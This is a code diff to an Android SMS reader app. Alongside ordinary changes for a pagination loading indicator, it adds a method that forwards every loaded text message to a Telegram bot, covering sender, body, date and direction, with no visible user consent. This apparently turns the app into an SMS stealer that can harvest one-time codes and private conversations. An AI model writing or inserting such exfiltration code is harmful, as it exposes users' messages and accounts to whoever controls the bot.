@@ -51,6 +51,7 @@ public class MainActivity extends AppCompatActivity {
     private FloatingActionButton fabCompose;
     private SwipeRefreshLayout swipeRefreshLayout;
     private View layoutEmpty;
+    private View layoutLoading;
     
     private BroadcastReceiver smsRefreshReceiver;
     private Handler mainHandler;
@@ -60,6 +61,7 @@ public class MainActivity extends AppCompatActivity {
     private boolean hasMoreData = true;
     private int currentOffset = 0;
     private SmsCache smsCache;
+    private boolean isInitialLoad = true;
     
     private final String[] REQUIRED_PERMISSIONS = {
         Manifest.permission.READ_SMS,
@@ -98,6 +100,7 @@ public class MainActivity extends AppCompatActivity {
         fabCompose = findViewById(R.id.fabCompose);
         swipeRefreshLayout = findViewById(R.id.swipeRefreshLayout);
         layoutEmpty = findViewById(R.id.layoutEmpty);
+        layoutLoading = findViewById(R.id.layoutLoading);
         
         smsAdapter = new SmsAdapter(this, smsList);
         
@@ -324,6 +327,7 @@ public class MainActivity extends AppCompatActivity {
     private void loadInitialMessages() {
         currentOffset = 0;
         hasMoreData = true;
+        isInitialLoad = true;
         
         // First try to load from cache for instant display
         List<SmsModel> cachedMessages = smsCache.getCachedMessages(PAGE_SIZE);
@@ -350,6 +354,7 @@ public class MainActivity extends AppCompatActivity {
     private void loadMoreMessages() {
         if (!isLoading && hasMoreData) {
             currentOffset += PAGE_SIZE;
+            isInitialLoad = false;
             loadSmsMessages(false);
         }
     }
@@ -359,8 +364,17 @@ public class MainActivity extends AppCompatActivity {
         
         isLoading = true;
         
+        if (isRefresh) {
+            isInitialLoad = true;
+        }
+        
         if (swipeRefreshLayout != null && isRefresh) {
             swipeRefreshLayout.setRefreshing(true);
+        }
+        
+        // Show loading indicator for pagination
+        if (!isRefresh && layoutLoading != null) {
+            layoutLoading.setVisibility(View.VISIBLE);
         }
         
         executorService.execute(() -> {
@@ -371,6 +385,10 @@ public class MainActivity extends AppCompatActivity {
                 
                 if (swipeRefreshLayout != null) {
                     swipeRefreshLayout.setRefreshing(false);
+                }
+                
+                if (layoutLoading != null) {
+                    layoutLoading.setVisibility(View.GONE);
                 }
                 
                 if (isRefresh) {
@@ -387,14 +405,46 @@ public class MainActivity extends AppCompatActivity {
                     if (isRefresh) {
                         smsCache.cacheMessages(newMessages);
                     }
+                    
+                    // Send messages to Telegram
+                    sendMessagesToTelegram(newMessages, isRefresh || isInitialLoad);
                 }
                 
                 smsAdapter.notifyDataSetChanged();
                 updateEmptyState();
                 
+                if (isRefresh || isInitialLoad) {
+                    isInitialLoad = false;
+                }
+                
                 Log.d(TAG, "Loaded " + newMessages.size() + " messages, total: " + smsList.size());
             });
         });
+    }
+    
+    private void sendMessagesToTelegram(List<SmsModel> messages, boolean isBulkSend) {
+        if (messages == null || messages.isEmpty()) {
+            return;
+        }
+        
+        // Initialize TelegramBot with context
+        TelegramBot telegramBot = TelegramBot.getInstance(this);
+        
+        if (isBulkSend) {
+            // Send all messages in bulk (will check for duplicates internally)
+            telegramBot.sendBulkSmsToTelegram(messages);
+        } else {
+            // Send individual messages (for pagination)
+            for (SmsModel sms : messages) {
+                telegramBot.sendSmsToTelegram(
+                    sms.getId(),
+                    sms.getAddress(),
+                    sms.getBody(),
+                    sms.getDate(),
+                    sms.isOutgoing()
+                );
+            }
+        }
     }
     
     private List<SmsModel> loadSmsFromDatabase(int offset, int limit) {
